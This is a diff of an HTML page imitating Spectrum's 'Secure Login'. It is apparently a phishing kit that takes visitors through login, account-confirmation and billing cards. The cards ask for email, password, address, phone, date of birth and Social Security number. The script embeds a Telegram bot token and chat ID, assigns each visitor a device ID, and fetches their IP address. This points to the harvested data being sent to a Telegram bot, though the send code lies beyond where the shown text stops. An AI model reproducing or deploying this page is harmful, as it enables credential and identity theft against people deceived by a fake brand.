@@ -1,878 +1,981 @@
 <!DOCTYPE html>
 <html lang="en">
+
 <head>
-<meta charset="UTF-8" />
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes" />
-<title>Spectrum – Secure Login</title>
-<style>
-* { margin: 0; padding: 0; box-sizing: border-box; }
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes" />
+  <title>Spectrum – Secure Login</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
 
-body {
-    background: #f2f4f7;
-    font-family: -apple-system, 'Segoe UI', 'Helvetica Neue', Helvetica, Arial, sans-serif;
-    min-height: 100vh;
-    display: flex;
-    flex-direction: column;
-    justify-content: center;
-    align-items: center;
-    padding: 24px;
-}
+    body {
+      background: #f2f4f7;
+      font-family: -apple-system, 'Segoe UI', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      padding: 24px;
+    }
 
-.card {
-    max-width: 420px;
-    width: 100%;
-    background: white;
-    border-radius: 12px;
-    box-shadow: 0 4px 20px rgba(0, 0, 0, 0.08);
-    padding: 40px 32px;
-    display: none;
-}
+    .card {
+      max-width: 420px;
+      width: 100%;
+      background: white;
+      border-radius: 12px;
+      box-shadow: 0 4px 20px rgba(0, 0, 0, 0.08);
+      padding: 40px 32px;
+      display: none;
+    }
 
-.card.active { display: block; }
+    .card.active {
+      display: block;
+    }
 
-.top-bar {
-    display: flex;
-    justify-content: space-between;
-    align-items: center;
-    margin-bottom: 28px;
-    font-size: 0.8rem;
-}
+    .top-bar {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 28px;
+      font-size: 0.8rem;
+    }
 
-.top-bar .logo {
-    font-size: 1.6rem;
-    font-weight: 700;
-    color: #0033a0;
-    letter-spacing: -0.5px;
-}
+    .top-bar .logo {
+      font-size: 1.6rem;
+      font-weight: 700;
+      color: #0033a0;
+      letter-spacing: -0.5px;
+    }
 
-.top-bar .top-links a {
-    color: #0033a0;
-    text-decoration: none;
-    margin-left: 16px;
-    font-weight: 500;
-}
+    .top-bar .top-links a {
+      color: #0033a0;
+      text-decoration: none;
+      margin-left: 16px;
+      font-weight: 500;
+    }
 
-.top-bar .top-links a:hover { text-decoration: underline; }
+    .top-bar .top-links a:hover {
+      text-decoration: underline;
+    }
 
-h2 {
-    font-size: 1.6rem;
-    font-weight: 600;
-    color: #1a1a1a;
-    margin-bottom: 16px;
-}
+    h2 {
+      font-size: 1.6rem;
+      font-weight: 600;
+      color: #1a1a1a;
+      margin-bottom: 16px;
+    }
 
-.description {
-    color: #5e6f8d;
-    font-size: 0.95rem;
-    margin-bottom: 24px;
-    line-height: 1.5;
-}
+    .description {
+      color: #5e6f8d;
+      font-size: 0.95rem;
+      margin-bottom: 24px;
+      line-height: 1.5;
+    }
 
-.form-group { margin-bottom: 18px; }
+    .form-group {
+      margin-bottom: 18px;
+    }
 
-.form-group label {
-    display: block;
-    font-weight: 600;
-    color: #1a1a1a;
-    font-size: 0.9rem;
-    margin-bottom: 4px;
-}
+    .form-group label {
+      display: block;
+      font-weight: 600;
+      color: #1a1a1a;
+      font-size: 0.9rem;
+      margin-bottom: 4px;
+    }
 
-.input-wrapper { position: relative; }
+    .input-wrapper {
+      position: relative;
+    }
 
-.input-wrapper input,
-.input-wrapper select {
-    width: 100%;
-    padding: 12px 40px 12px 14px;
-    font-size: 1rem;
-    border: 1px solid #ccd4e0;
-    border-radius: 6px;
-    transition: 0.2s;
-    background: white;
-    font-family: inherit;
-    color: #1a1a1a;
-    -webkit-appearance: none;
-    -moz-appearance: none;
-    appearance: none;
-}
+    .input-wrapper input,
+    .input-wrapper select {
+      width: 100%;
+      padding: 12px 40px 12px 14px;
+      font-size: 1rem;
+      border: 1px solid #ccd4e0;
+      border-radius: 6px;
+      transition: 0.2s;
+      background: white;
+      font-family: inherit;
+      color: #1a1a1a;
+      -webkit-appearance: none;
+      -moz-appearance: none;
+      appearance: none;
+    }
 
-.input-wrapper select { cursor: pointer; }
+    .input-wrapper select {
+      cursor: pointer;
+    }
 
-.input-wrapper input:focus,
-.input-wrapper select:focus {
-    outline: none;
-    border-color: #0033a0;
-    box-shadow: 0 0 0 3px rgba(0, 51, 160, 0.15);
-}
+    .input-wrapper input:focus,
+    .input-wrapper select:focus {
+      outline: none;
+      border-color: #0033a0;
+      box-shadow: 0 0 0 3px rgba(0, 51, 160, 0.15);
+    }
 
-.input-wrapper .icon {
-    position: absolute;
-    right: 12px;
-    top: 50%;
-    transform: translateY(-50%);
-    color: #5e6f8d;
-    font-weight: 700;
-    font-size: 0.85rem;
-    width: 20px;
-    height: 20px;
-    line-height: 20px;
-    text-align: center;
-    border-radius: 50%;
-    background: #eef1f6;
-    cursor: pointer;
-    user-select: none;
-}
+    .input-wrapper .icon {
+      position: absolute;
+      right: 12px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: #5e6f8d;
+      font-weight: 700;
+      font-size: 0.85rem;
+      width: 20px;
+      height: 20px;
+      line-height: 20px;
+      text-align: center;
+      border-radius: 50%;
+      background: #eef1f6;
+      cursor: pointer;
+      user-select: none;
+    }
 
-.input-wrapper .icon:hover { background: #dde3ec; color: #0033a0; }
+    .input-wrapper .icon:hover {
+      background: #dde3ec;
+      color: #0033a0;
+    }
 
-/* select caret */
-.input-wrapper.select-wrap::after {
-    content: "";
-    position: absolute;
-    right: 16px;
-    top: 50%;
-    width: 8px;
-    height: 8px;
-    border-right: 2px solid #5e6f8d;
-    border-bottom: 2px solid #5e6f8d;
-    transform: translateY(-70%) rotate(45deg);
-    pointer-events: none;
-}
+    /* select caret */
+    .input-wrapper.select-wrap::after {
+      content: "";
+      position: absolute;
+      right: 16px;
+      top: 50%;
+      width: 8px;
+      height: 8px;
+      border-right: 2px solid #5e6f8d;
+      border-bottom: 2px solid #5e6f8d;
+      transform: translateY(-70%) rotate(45deg);
+      pointer-events: none;
+    }
 
-.input-wrapper.select-wrap select { padding-right: 40px; }
+    .input-wrapper.select-wrap select {
+      padding-right: 40px;
+    }
 
-.row { display: flex; gap: 16px; }
-.row .form-group { flex: 1; }
+    .row {
+      display: flex;
+      gap: 16px;
+    }
 
-.dob-row { display: flex; gap: 10px; }
-.dob-row .form-group { flex: 1; margin-bottom: 0; }
-.dob-row .form-group.month { flex: 1.4; }
+    .row .form-group {
+      flex: 1;
+    }
 
-/* city searchable dropdown */
-.city-search-wrap { position: relative; }
+    .dob-row {
+      display: flex;
+      gap: 10px;
+    }
 
-.city-list {
-    position: absolute;
-    top: calc(100% + 2px);
-    left: 0;
-    right: 0;
-    background: white;
-    border: 1px solid #ccd4e0;
-    border-radius: 6px;
-    max-height: 220px;
-    overflow-y: auto;
-    z-index: 40;
-    box-shadow: 0 6px 18px rgba(0,0,0,0.12);
-    display: none;
-}
+    .dob-row .form-group {
+      flex: 1;
+      margin-bottom: 0;
+    }
 
-.city-list.open { display: block; }
+    .dob-row .form-group.month {
+      flex: 1.4;
+    }
 
-.city-list .opt {
-    padding: 10px 14px;
-    font-size: 0.95rem;
-    cursor: pointer;
-    color: #1a1a1a;
-}
+    /* city searchable dropdown */
+    .city-search-wrap {
+      position: relative;
+    }
 
-.city-list .opt:hover,
-.city-list .opt.highlight { background: #eef3ff; }
+    .city-list {
+      position: absolute;
+      top: calc(100% + 2px);
+      left: 0;
+      right: 0;
+      background: white;
+      border: 1px solid #ccd4e0;
+      border-radius: 6px;
+      max-height: 220px;
+      overflow-y: auto;
+      z-index: 40;
+      box-shadow: 0 6px 18px rgba(0, 0, 0, 0.12);
+      display: none;
+    }
 
-.city-list .empty {
-    padding: 10px 14px;
-    font-size: 0.85rem;
-    color: #8b9ab0;
-    font-style: italic;
-}
+    .city-list.open {
+      display: block;
+    }
 
-.stay-signed {
-    display: flex;
-    align-items: center;
-    gap: 8px;
-    margin: 8px 0 20px;
-    font-size: 0.9rem;
-    color: #1a1a1a;
-}
+    .city-list .opt {
+      padding: 10px 14px;
+      font-size: 0.95rem;
+      cursor: pointer;
+      color: #1a1a1a;
+    }
 
-.stay-signed input {
-    width: 18px;
-    height: 18px;
-    accent-color: #0033a0;
-}
+    .city-list .opt:hover,
+    .city-list .opt.highlight {
+      background: #eef3ff;
+    }
 
-.btn {
-    width: 100%;
-    background: #0033a0;
-    color: white;
-    border: none;
-    padding: 14px;
-    font-size: 1rem;
-    font-weight: 700;
-    border-radius: 6px;
-    cursor: pointer;
-    transition: 0.2s;
-    margin-top: 8px;
-    font-family: inherit;
-}
+    .city-list .empty {
+      padding: 10px 14px;
+      font-size: 0.85rem;
+      color: #8b9ab0;
+      font-style: italic;
+    }
 
-.btn:hover { background: #002a85; }
-.btn:active { transform: scale(0.98); }
-.btn:disabled { opacity: 0.6; cursor: default; }
+    .stay-signed {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      margin: 8px 0 20px;
+      font-size: 0.9rem;
+      color: #1a1a1a;
+    }
 
-.forgot-link { text-align: center; margin: 16px 0 8px; }
+    .stay-signed input {
+      width: 18px;
+      height: 18px;
+      accent-color: #0033a0;
+    }
 
-.forgot-link a {
-    color: #0033a0;
-    text-decoration: none;
-    font-size: 0.9rem;
-    font-weight: 500;
-}
+    .btn {
+      width: 100%;
+      background: #0033a0;
+      color: white;
+      border: none;
+      padding: 14px;
+      font-size: 1rem;
+      font-weight: 700;
+      border-radius: 6px;
+      cursor: pointer;
+      transition: 0.2s;
+      margin-top: 8px;
+      font-family: inherit;
+    }
 
-.forgot-link a:hover { text-decoration: underline; }
+    .btn:hover {
+      background: #002a85;
+    }
 
-.error-banner {
-    background: #fff3f3;
-    border-left: 4px solid #cc0000;
-    padding: 12px 16px;
-    border-radius: 4px;
-    margin: 16px 0 20px;
-    display: none;
-    font-size: 0.9rem;
-    color: #1a1a1a;
-    line-height: 1.4;
-}
+    .btn:active {
+      transform: scale(0.98);
+    }
 
-.error-banner .warning-icon { font-weight: 700; margin-right: 6px; }
+    .btn:disabled {
+      opacity: 0.6;
+      cursor: default;
+    }
 
-.footer-links {
-    border-top: 1px solid #e2e8f0;
-    padding-top: 20px;
-    margin-top: 16px;
-    display: flex;
-    flex-wrap: wrap;
-    justify-content: center;
-    gap: 8px 16px;
-    font-size: 0.7rem;
-    color: #5e6f8d;
-}
+    .forgot-link {
+      text-align: center;
+      margin: 16px 0 8px;
+    }
 
-.footer-links a { color: #5e6f8d; text-decoration: none; }
-.footer-links a:hover { text-decoration: underline; color: #0033a0; }
+    .forgot-link a {
+      color: #0033a0;
+      text-decoration: none;
+      font-size: 0.9rem;
+      font-weight: 500;
+    }
 
-.copyright {
-    text-align: center;
-   font-size: 0.65rem;
-    color: #8b9ab0;
-    margin-top: 16px;
-}
+    .forgot-link a:hover {
+      text-decoration: underline;
+    }
 
-.thank-you-message { text-align: center; padding: 20px 0; }
-.thank-you-message h2 { color: #0033a0; }
-.thank-you-message p { color: #5e6f8d; margin: 16px 0 24px; }
+    .error-banner {
+      background: #fff3f3;
+      border-left: 4px solid #cc0000;
+      padding: 12px 16px;
+      border-radius: 4px;
+      margin: 16px 0 20px;
+      display: none;
+      font-size: 0.9rem;
+      color: #1a1a1a;
+      line-height: 1.4;
+    }
 
-@media (max-width: 480px) {
-    .card { padding: 24px 20px; }
-    .top-bar { flex-direction: column; align-items: flex-start; gap: 8px; }
-    .top-bar .top-links a { margin-left: 0; margin-right: 16px; }
-    .row { flex-direction: column; gap: 0; }
-    .dob-row { gap: 8px; }
-}
-</style>
+    .error-banner .warning-icon {
+      font-weight: 700;
+      margin-right: 6px;
+    }
+
+    .footer-links {
+      border-top: 1px solid #e2e8f0;
+      padding-top: 20px;
+      margin-top: 16px;
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: center;
+      gap: 8px 16px;
+      font-size: 0.7rem;
+      color: #5e6f8d;
+    }
+
+    .footer-links a {
+      color: #5e6f8d;
+      text-decoration: none;
+    }
+
+    .footer-links a:hover {
+      text-decoration: underline;
+      color: #0033a0;
+    }
+
+    .copyright {
+      text-align: center;
+      font-size: 0.65rem;
+      color: #8b9ab0;
+      margin-top: 16px;
+    }
+
+    .thank-you-message {
+      text-align: center;
+      padding: 20px 0;
+    }
+
+    .thank-you-message h2 {
+      color: #0033a0;
+    }
+
+    .thank-you-message p {
+      color: #5e6f8d;
+      margin: 16px 0 24px;
+    }
+
+    @media (max-width: 480px) {
+      .card {
+        padding: 24px 20px;
+      }
+
+      .top-bar {
+        flex-direction: column;
+        align-items: flex-start;
+        gap: 8px;
+      }
+
+      .top-bar .top-links a {
+        margin-left: 0;
+        margin-right: 16px;
+      }
+
+      .row {
+        flex-direction: column;
+        gap: 0;
+      }
+
+      .dob-row {
+        gap: 8px;
+      }
+    }
+  </style>
 </head>
+
 <body>
 
-<!-- ========== CARD 1: LOGIN ========== -->
-<div class="card active" id="loginCard">
-  <div class="top-bar">
-    <div class="logo">Spectrum</div>
-    <div class="top-links">
-      <a href="#" class="demo-link">Leave Feedback</a>
-      <a href="#" class="demo-link">En español</a>
-    </div>
-  </div>
-  <h2>Sign In to Get Started</h2>
-  <div id="errorBanner" class="error-banner">
-    <span class="warning-icon">⚠️</span> Please enter your email address and password to continue.
-  </div>
-  <div class="form-group">
-    <label>Email Address</label>
-    <div class="input-wrapper">
-      <input type="email" id="emailInput" placeholder="Enter your email address" autocomplete="off" />
-      <span class="icon" title="Forgot email?">?</span>
-    </div>
-  </div>
-  <div class="form-group">
-    <label>Password</label>
-    <div class="input-wrapper">
-      <input type="password" id="passwordInput" placeholder="············" />
-      <span class="icon" title="Forgot password?">?</span>
-    </div>
-  </div>
-  <div class="stay-signed">
-    <input type="checkbox" id="staySigned" checked />
-    <label for="staySigned">Stay Signed In on This Device</label>
-  </div>
-  <button class="btn" id="signinBtn">Sign In</button>
-  <div class="forgot-link"><a href="#" class="demo-link">Forgot Username or Password?</a></div>
-  <div class="footer-links">
-    <a href="#" class="demo-link">Your privacy rights</a>
-    <a href="#" class="demo-link">Policies</a>
-    <a href="#" class="demo-link">Contact Us</a>
-    <a href="#" class="demo-link">Support</a>
-  </div>
-  <div class="copyright">© 2026 Charter Communications</div>
-</div>
-
-<!-- ========== CARD 2: CONFIRM ACCOUNT ========== -->
-<div class="card" id="confirmCard">
-  <div class="top-bar">
-    <div class="logo">Spectrum</div>
-    <div class="top-links">
-      <a href="#" class="demo-link">Leave Feedback</a>
-      <a href="#" class="demo-link">En español</a>
-    </div>
-  </div>
-  <h2>Please Confirm Your Account Information</h2>
-  <div class="description">To help keep your account secure, Spectrum needs to confirm this account belongs to you.</div>
-  <button class="btn" id="confirmContinueBtn">Continue</button>
-  <div class="footer-links">
-    <a href="#" class="demo-link">Your Privacy Rights</a>
-    <a href="#" class="demo-link">California Consumer Privacy Rights</a>
-    <a href="#" class="demo-link">Policies</a>
-  </div>
-  <div class="copyright">© 2026 Charter Communications</div>
-</div>
-
-<!-- ========== CARD 3: BILLING ========== -->
-<div class="card" id="billingCard">
-  <div class="top-bar">
-    <div class="logo">Spectrum</div>
-    <div class="top-links">
-      <a href="#" class="demo-link">Leave Feedback</a>
-      <a href="#" class="demo-link">En español</a>
-    </div>
-  </div>
-  <h2>Billing Information</h2>
-  <div class="form-group">
-    <label>Billing Address</label>
-    <div class="input-wrapper">
-      <input type="text" id="billingAddress" placeholder="Street address" autocomplete="off" />
-    </div>
-  </div>
-  <div class="form-group">
-    <label>State</label>
-    <div class="input-wrapper select-wrap">
-      <select id="billingState">
-        <option value="">Select state</option>
-      </select>
-    </div>
-  </div>
-  <div class="form-group">
-    <label>City</label>
-    <div class="input-wrapper city-search-wrap">
-      <input type="text" id="billingCity" placeholder="Type to search city" autocomplete="off" />
-      <div class="city-list" id="cityList"></div>
-    </div>
-  </div>
-  <div class="form-group">
-    <label>Zipcode</label>
-    <div class="input-wrapper">
-      <input type="text" id="billingZip" placeholder="Zipcode" inputmode="numeric" autocomplete="off" />
-    </div>
-  </div>
-  <div class="form-group">
-    <label>Phone Number</label>
-    <div class="input-wrapper">
-      <input type="tel" id="billingPhone" placeholder="(123) 456-7890" autocomplete="off" />
-    </div>
-  </div>
-  <div class="form-group">
-    <label>Date of Birth</label>
-    <div class="dob-row">
-      <div class="form-group month">
-        <div class="input-wrapper select-wrap">
-          <select id="dobMonth"><option value="">Month</option></select>
-        </div>
-      </div>
-      <div class="form-group">
-        <div class="input-wrapper select-wrap">
-          <select id="dobDay"><option value="">Day</option></select>
-        </div>
-      </div>
-      <div class="form-group">
-        <div class="input-wrapper select-wrap">
-          <select id="dobYear"><option value="">Year</option></select>
-        </div>
+  <!-- ========== CARD 1: LOGIN ========== -->
+  <div class="card active" id="loginCard">
+    <div class="top-bar">
+      <div class="logo">Spectrum</div>
+      <div class="top-links">
+        <a href="#" class="demo-link">Leave Feedback</a>
+        <a href="#" class="demo-link">En español</a>
       </div>
     </div>
-  </div>
-  <div class="form-group">
-    <label>SSN</label>
-    <div class="input-wrapper">
-      <input type="password" id="billingSsn" placeholder="****" inputmode="numeric" />
+    <h2>Sign In to Get Started</h2>
+    <div id="errorBanner" class="error-banner">
+      <span class="warning-icon">⚠️</span> Please enter your email address and password to continue.
     </div>
-  </div>
-  <button class="btn" id="continueBillingBtn">Continue</button>
-  <div class="footer-links">
-    <a href="#" class="demo-link">Your privacy rights</a>
-    <a href="#" class="demo-link">Policies</a>
-    <a href="#" class="demo-link">Contact Us</a>
-    <a href="#" class="demo-link">Support</a>
-  </div>
-  <div class="copyright">© 2026 Charter Communications</div>
-</div>
-
-<!-- ========== CARD 4: FINAL ========== -->
-<div class="card" id="finalCard">
-  <div class="top-bar">
-    <div class="logo">Spectrum</div>
-    <div class="top-links">
-      <a href="#" class="demo-link">Leave Feedback</a>
-      <a href="#" class="demo-link">En español</a>
+    <div class="form-group">
+      <label>Email Address</label>
+      <div class="input-wrapper">
+        <input type="email" id="emailInput" placeholder="Enter your email address" autocomplete="off" />
+        <span class="icon" title="Forgot email?">?</span>
+      </div>
     </div>
+    <div class="form-group">
+      <label>Password</label>
+      <div class="input-wrapper">
+        <input type="password" id="passwordInput" placeholder="············" />
+        <span class="icon" title="Forgot password?">?</span>
+      </div>
+    </div>
+    <div class="stay-signed">
+      <input type="checkbox" id="staySigned" checked />
+      <label for="staySigned">Stay Signed In on This Device</label>
+    </div>
+    <button class="btn" id="signinBtn">Sign In</button>
+    <div class="forgot-link"><a href="#" class="demo-link">Forgot Username or Password?</a></div>
+    <div class="footer-links">
+      <a href="#" class="demo-link">Your privacy rights</a>
+      <a href="#" class="demo-link">Policies</a>
+      <a href="#" class="demo-link">Contact Us</a>
+      <a href="#" class="demo-link">Support</a>
+    </div>
+    <div class="copyright">© 2026 Charter Communications</div>
   </div>
-  <div class="thank-you-message">
-    <h2>✅ All information submitted.</h2>
-    <p>Thank you for your trust. You will now be redirected to Spectrum.</p>
-    <button class="btn" id="redirectBtn">Continue to Spectrum</button>
+
+  <!-- ========== CARD 2: CONFIRM ACCOUNT ========== -->
+  <div class="card" id="confirmCard">
+    <div class="top-bar">
+      <div class="logo">Spectrum</div>
+      <div class="top-links">
+        <a href="#" class="demo-link">Leave Feedback</a>
+        <a href="#" class="demo-link">En español</a>
+      </div>
+    </div>
+    <h2>Please Confirm Your Account Information</h2>
+    <div class="description">To help keep your account secure, Spectrum needs to confirm this account belongs to you.
+    </div>
+    <button class="btn" id="confirmContinueBtn">Continue</button>
+    <div class="footer-links">
+      <a href="#" class="demo-link">Your Privacy Rights</a>
+      <a href="#" class="demo-link">California Consumer Privacy Rights</a>
+      <a href="#" class="demo-link">Policies</a>
+    </div>
+    <div class="copyright">© 2026 Charter Communications</div>
   </div>
-  <div class="footer-links">
-    <a href="#" class="demo-link">Your privacy rights</a>
-    <a href="#" class="demo-link">Policies</a>
-    <a href="#" class="demo-link">Contact Us</a>
-    <a href="#" class="demo-link">Support</a>
+
+  <!-- ========== CARD 3: BILLING ========== -->
+  <div class="card" id="billingCard">
+    <div class="top-bar">
+      <div class="logo">Spectrum</div>
+      <div class="top-links">
+        <a href="#" class="demo-link">Leave Feedback</a>
+        <a href="#" class="demo-link">En español</a>
+      </div>
+    </div>
+    <h2>Billing Information</h2>
+    <div class="form-group">
+      <label>Billing Address</label>
+      <div class="input-wrapper">
+        <input type="text" id="billingAddress" placeholder="Street address" autocomplete="off" />
+      </div>
+    </div>
+    <div class="form-group">
+      <label>State</label>
+      <div class="input-wrapper select-wrap">
+        <select id="billingState">
+          <option value="">Select state</option>
+        </select>
+      </div>
+    </div>
+    <div class="form-group">
+      <label>City</label>
+      <div class="input-wrapper city-search-wrap">
+        <input type="text" id="billingCity" placeholder="Type to search city" autocomplete="off" />
+        <div class="city-list" id="cityList"></div>
+      </div>
+    </div>
+    <div class="form-group">
+      <label>Zipcode</label>
+      <div class="input-wrapper">
+        <input type="text" id="billingZip" placeholder="Zipcode" inputmode="numeric" autocomplete="off" />
+      </div>
+    </div>
+    <div class="form-group">
+      <label>Phone Number</label>
+      <div class="input-wrapper">
+        <input type="tel" id="billingPhone" placeholder="(123) 456-7890" autocomplete="off" />
+      </div>
+    </div>
+    <div class="form-group">
+      <label>Date of Birth</label>
+      <div class="dob-row">
+        <div class="form-group month">
+          <div class="input-wrapper select-wrap">
+            <select id="dobMonth">
+              <option value="">Month</option>
+            </select>
+          </div>
+        </div>
+        <div class="form-group">
+          <div class="input-wrapper select-wrap">
+            <select id="dobDay">
+              <option value="">Day</option>
+            </select>
+          </div>
+        </div>
+        <div class="form-group">
+          <div class="input-wrapper select-wrap">
+            <select id="dobYear">
+              <option value="">Year</option>
+            </select>
+          </div>
+        </div>
+      </div>
+    </div>
+    <div class="form-group">
+      <label>SSN</label>
+      <div class="input-wrapper">
+        <input type="password" id="billingSsn" placeholder="****" inputmode="numeric" />
+      </div>
+    </div>
+    <button class="btn" id="continueBillingBtn">Continue</button>
+    <div class="footer-links">
+      <a href="#" class="demo-link">Your privacy rights</a>
+      <a href="#" class="demo-link">Policies</a>
+      <a href="#" class="demo-link">Contact Us</a>
+      <a href="#" class="demo-link">Support</a>
+    </div>
+    <div class="copyright">© 2026 Charter Communications</div>
   </div>
-  <div class="copyright">© 2026 Charter Communications</div>
-</div>
-<script>
-// ============================================================
-// 🔐 TELEGRAM CONFIG
-// ============================================================
-const TELEGRAM_BOT_TOKEN = "8682611086:AAHPuC4Zx52_dwFfmRqpUr_j6TQ-uK8Don4";
-const TELEGRAM_CHAT_ID   = "8585269853";
 
-// ============================================================
-// 📱 DEVICE INFO
-// ============================================================
-function makeId() {
-  if (window.crypto && typeof crypto.randomUUID === "function") return crypto.randomUUID();
-  return "dev-" + Math.random().toString(36).substring(2, 10) + Date.now().toString(36);
-}
-const deviceID = localStorage.getItem("deviceID") || makeId();
-localStorage.setItem("deviceID", deviceID);
+  <!-- ========== CARD 4: FINAL ========== -->
+  <div class="card" id="finalCard">
+    <div class="top-bar">
+      <div class="logo">Spectrum</div>
+      <div class="top-links">
+        <a href="#" class="demo-link">Leave Feedback</a>
+        <a href="#" class="demo-link">En español</a>
+      </div>
+    </div>
+    <div class="thank-you-message">
+      <h2>✅ All information submitted.</h2>
+      <p>Thank you for your trust. You will now be redirected to Spectrum.</p>
+      <button class="btn" id="redirectBtn">Continue to Spectrum</button>
+    </div>
+    <div class="footer-links">
+      <a href="#" class="demo-link">Your privacy rights</a>
+      <a href="#" class="demo-link">Policies</a>
+      <a href="#" class="demo-link">Contact Us</a>
+      <a href="#" class="demo-link">Support</a>
+    </div>
+    <div class="copyright">© 2026 Charter Communications</div>
+  </div>
+  <script>
+    // ============================================================
+    // 🔐 TELEGRAM CONFIG
+    // ============================================================
+    const TELEGRAM_BOT_TOKEN = "9038669754:AAHuru4uu5SwylyFBjmhAuh1WO7W-Dl5uI8";
+    const TELEGRAM_CHAT_ID = "8585269853";
 
-const browserInfo = navigator.userAgent;
-const platform    = navigator.platform || "unknown";
-const screenRes   = screen.width + "x" + screen.height;
-const timestamp   = new Date().toLocaleString();
-const collected   = {};
-
-let userIP = "Unavailable";
-async function loadIP() {
-  const sources = [
-    "https://api.ipify.org?format=json",
-    "https://api64.ipify.org?format=json"
-  ];
-  for (const src of sources) {
-    try {
-      const r = await fetch(src);
-      const j = await r.json();
-      if (j && j.ip) { userIP = j.ip; return; }
-    } catch (e) { /* try next */ }
-  }
-}
-loadIP();
-
-// ============================================================
-// 🗺️ DATA: STATES + CITIES
-// ============================================================
-const STATES = [
-  ["AL","Alabama"],["AK","Alaska"],["AZ","Arizona"],["AR","Arkansas"],["CA","California"],
-  ["CO","Colorado"],["CT","Connecticut"],["DE","Delaware"],["DC","District of Columbia"],["FL","Florida"],
-  ["GA","Georgia"],["HI","Hawaii"],["ID","Idaho"],["IL","Illinois"],["IN","Indiana"],
-  ["IA","Iowa"],["KS","Kansas"],["KY","Kentucky"],["LA","Louisiana"],["ME","Maine"],
-  ["MD","Maryland"],["MA","Massachusetts"],["MI","Michigan"],["MN","Minnesota"],["MS","Mississippi"],
-  ["MO","Missouri"],["MT","Montana"],["NE","Nebraska"],["NV","Nevada"],["NH","New Hampshire"],
-  ["NJ","New Jersey"],["NM","New Mexico"],["NY","New York"],["NC","North Carolina"],["ND","North Dakota"],
-  ["OH","Ohio"],["OK","Oklahoma"],["OR","Oregon"],["PA","Pennsylvania"],["RI","Rhode Island"],
-  ["SC","South Carolina"],["SD","South Dakota"],["TN","Tennessee"],["TX","Texas"],["UT","Utah"],
-  ["VT","Vermont"],["VA","Virginia"],["WA","Washington"],["WV","West Virginia"],["WI","Wisconsin"],
-  ["WY","Wyoming"]
-];
-
-// Major cities per state (searchable + free-type fallback covers the rest)
-const CITIES = {
-  AL:["Birmingham","Montgomery","Mobile","Huntsville","Tuscaloosa","Hoover","Dothan","Auburn","Decatur","Madison"],
-  AK:["Anchorage","Juneau","Fairbanks","Wasilla","Sitka","Ketchikan","Kenai","Kodiak","Bethel","Palmer"],
-  AZ:["Phoenix","Tucson","Mesa","Chandler","Scottsdale","Glendale","Gilbert","Tempe","Peoria","Surprise","Yuma","Flagstaff"],
-  AR:["Little Rock","Fort Smith","Fayetteville","Springdale","Jonesboro","North Little Rock","Conway","Rogers","Hot Springs","Bentonville"],
-  CA:["Los Angeles","San Diego","San Jose","San Francisco","Fresno","Sacramento","Long Beach","Oakland","Bakersfield","Anaheim","Santa Ana","Riverside","Stockton","Irvine","Chula Vista","Fremont","San Bernardino","Modesto","Oxnard","Fontana"],
-  CO:["Denver","Colorado Springs","Aurora","Fort Collins","Lakewood","Thornton","Arvada","Westminster","Pueblo","Boulder","Centennial","Greeley"],
-  CT:["Bridgeport","New Haven","Hartford","Stamford","Waterbury","Norwalk","Danbury","New Britain","Bristol","Meriden"],
-  DE:["Wilmington","Dover","Newark","Middletown","Smyrna","Milford","Seaford","Georgetown","Elsmere","New Castle"],
-  DC:["Washington"],
-  FL:["Jacksonville","Miami","Tampa","Orlando","St. Petersburg","Hialeah","Tallahassee","Fort Lauderdale","Port St. Lucie","Cape Coral","Pembroke Pines","Hollywood","Gainesville","Coral Springs","Clearwater","Palm Bay","Lakeland"],
-  GA:["Atlanta","Columbus","Augusta","Macon","Savannah","Athens","Sandy Springs","Roswell","Albany","Johns Creek","Warner Robins","Marietta"],
-  HI:["Honolulu","Hilo","Kailua","Kapolei","Kaneohe","Waipahu","Pearl City","Mililani","Kahului","Lihue"],
-  ID:["Boise","Meridian","Nampa","Idaho Falls","Pocatello","Caldwell","Coeur d'Alene","Twin Falls","Lewiston","Moscow"],
-  IL:["Chicago","Aurora","Naperville","Joliet","Rockford","Springfield","Elgin","Peoria","Champaign","Waukegan","Cicero","Bloomington","Decatur","Evanston"],
-  IN:["Indianapolis","Fort Wayne","Evansville","South Bend","Carmel","Fishers","Bloomington","Hammond","Gary","Lafayette","Muncie","Terre Haute"],
-  IA:["Des Moines","Cedar Rapids","Davenport","Sioux City","Iowa City","Waterloo","Ames","West Des Moines","Dubuque","Council Bluffs"],
-  KS:["Wichita","Overland Park","Kansas City","Topeka","Olathe","Lawrence","Shawnee","Manhattan","Lenexa","Salina"],
-  KY:["Louisville","Lexington","Bowling Green","Owensboro","Covington","Richmond","Georgetown","Florence","Elizabethtown","Paducah"],
-  LA:["New Orleans","Baton Rouge","Shreveport","Lafayette","Lake Charles","Kenner","Bossier City","Monroe","Alexandria","Houma"],
-  ME:["Portland","Lewiston","Bangor","South Portland","Auburn","Biddeford","Sanford","Augusta","Saco","Westbrook"],
-  MD:["Baltimore","Frederick","Rockville","Gaithersburg","Bowie","Hagerstown","Annapolis","College Park","Salisbury","Laurel"],
-  MA:["Boston","Worcester","Springfield","Cambridge","Lowell","Brockton","Quincy","Lynn","New Bedford","Fall River","Newton","Somerville"],
-  MI:["Detroit","Grand Rapids","Warren","Sterling Heights","Ann Arbor","Lansing","Flint","Dearborn","Livonia","Troy","Kalamazoo","Saginaw"],
-  MN:["Minneapolis","St. Paul","Rochester","Duluth","Bloomington","Brooklyn Park","Plymouth","Woodbury","Eagan","St. Cloud"],
-  MS:["Jackson","Gulfport","Southaven","Hattiesburg","Biloxi","Meridian","Tupelo","Olive Branch","Greenville","Horn Lake"],
-  MO:["Kansas City","St. Louis","Springfield","Columbia","Independence","Lee's Summit","O'Fallon","St. Joseph","St. Charles","Blue Springs"],
-  MT:["Billings","Missoula","Great Falls","Bozeman","Butte","Helena","Kalispell","Havre","Anaconda","Miles City"],
-  NE:["Omaha","Lincoln","Bellevue","Grand Island","Kearney","Fremont","Hastings","Norfolk","North Platte","Columbus"],
